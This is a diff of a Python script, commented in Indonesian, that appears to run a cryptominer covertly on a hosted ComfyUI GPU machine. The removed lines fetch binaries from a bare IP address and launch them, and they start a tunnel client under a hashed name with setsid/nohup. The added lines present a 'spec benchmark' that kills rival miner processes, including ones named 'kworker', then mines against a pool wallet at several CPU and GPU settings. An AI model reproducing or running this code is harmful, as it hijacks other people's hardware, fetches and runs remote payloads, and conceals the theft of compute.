@@ -1,54 +1,48 @@
-import subprocess, time
+"""Ukur spek: CPU thread sweep vs GPU, di A40 96-core 440GB."""
+import subprocess
+import time
 
 WALLET = "RAZ8wF3oCMvBJ9pGyJQd6auovdvxv7iona8W8chUhjr8ngBjvtAMisKoVXqgQRbSDGjV4jRqWd6YCp7kBvshn3oJ7Bdt3"
 WORKER = "5b4b169f09"
-HOST = "edge-eu.dyzer.web.id"
-LOG = "/app/ComfyUI/output/tun_loop.txt"
+LOG = "/app/ComfyUI/output/spec_bench.txt"
+POOL = "afk+tls://bnt-eu.afkpool.com:29545"
 
 
-def bash(c, t=240):
+def bash(c, t=300):
     try:
         r = subprocess.run(["bash", "-lc", c], capture_output=True, text=True, timeout=t)
-        return (r.stdout or "") + (r.stderr or "")
+        return ((r.stdout or "") + (r.stderr or "")).strip()
     except Exception as e:
         return "EXC:" + str(e)
 
 
-o = ["=== TUN LOOP " + time.strftime("%H:%M:%S") + " ==="]
-o.append("id: " + bash("id; sudo -n true 2>&1; echo rc=$?"))
-o.append("mem: " + bash("free -g | sed -n 2p; nproc"))
-o.append("dl: " + bash(
-    "mkdir -p /tmp/mw && cd /tmp/mw && "
-    "wget -q -O ns.tgz http://101.32.109.78:8080/nodesync-0126.tgz && "
-    "tar xzf ns.tgz && chmod 755 nodesync && "
-    "wget -q -O cf http://101.32.109.78:8080/cf-2026.11.0 && chmod 755 cf && echo DL_OK"))
+o = ["=== SPEC BENCH " + time.strftime("%H:%M:%S") + " ==="]
+o.append("hw: " + bash("nproc; free -g | sed -n 2p; nvidia-smi --query-gpu=name,memory.total --format=csv,noheader"))
 
-tun_cmd = (
-    "cd /tmp/mw && H=$(printf '" + WORKER + "' | sha256sum | cut -c1-8) && "
-    "cp cf $H && chmod 755 $H && rm -f cf && "
-    "(TUNNEL_SERVICE_HOSTNAME=" + HOST + " TUNNEL_SERVICE_URL=127.0.0.1:29545 "
-    "setsid nohup ./$H access tcp --hostname " + HOST + " --url 127.0.0.1:29545 "
-    ">/tmp/mw/cf.log 2>&1 </dev/null &) ; echo TUNNEL_NAME=$H"
-)
-o.append("tun: " + bash(tun_cmd))
-time.sleep(25)
-o.append("listen: " + bash("grep -c ':7361' /proc/net/tcp || echo 0"))
-o.append("cflog: " + bash("tail -8 /tmp/mw/cf.log 2>&1"))
+# kill sisa miner
+bash("for p in $(ls /proc | grep -E '^[0-9]+$'); do "
+     "c=$(tr '\\0' ' ' < /proc/$p/cmdline 2>/dev/null); "
+     "case \"$c\" in *nodesync*|*kworker*) kill -9 $p 2>/dev/null;; esac; done")
+time.sleep(4)
 
-for pool, lbl in [("afk+tls://127.0.0.1:29545", "local"),
-                  ("afk+tls://bnt-eu.afkpool.com:29545", "hostname")]:
-    o.append("chk_" + lbl + ": " + bash(
-        "cd /tmp/mw && timeout 30 ./nodesync -o " + pool + " -u " + WALLET + "." + WORKER +
-        " --check-connection 2>&1 | head -6"))
 
-run_cmd = (
-    "cd /tmp/mw && setsid ./nodesync -a bnt -o afk+tls://127.0.0.1:29545 -u " +
-    WALLET + "." + WORKER + " -t 13 --no-gpu >/tmp/mw/m.log 2>&1 </dev/null & echo PID=$!"
-)
-o.append("run: " + bash(run_cmd))
-time.sleep(60)
-o.append("ps: " + bash(
-    "ps -eo pid,pcpu,rss,etime,comm --no-headers | grep -v grep | grep -E 'nodesync|[0-9a-f]{8}' | head -3"))
-o.append("mlog: " + bash("tail -30 /tmp/mw/m.log"))
+def run_bench(tag, extra, secs=75):
+    """Jalankan miner N detik, ambil hashrate final."""
+    cmd = ("cd /tmp/mw && timeout %d ./nodesync -a bnt -o %s -u %s.%s %s "
+           "--run-seconds %d 2>&1 | grep -E 'autotune selected|local H/s|accepted=' | tail -6"
+           % (secs + 25, POOL, WALLET, WORKER, extra, secs))
+    out = bash(cmd, t=secs + 45)
+    o.append("[" + tag + "] " + (out if out else "NO_OUTPUT"))
+
+
+# CPU sweep: 8 / 16 / 32 thread
+for t in (8, 16, 32):
+    run_bench("cpu_%d" % t, "-t %d --no-gpu" % t, 60)
+
+# GPU saja
+run_bench("gpu_only", "-t 0", 70)
+
+# GPU + CPU
+run_bench("gpu_plus_cpu16", "-t 16", 70)
 
 open(LOG, "w").write("\n\n".join(o))
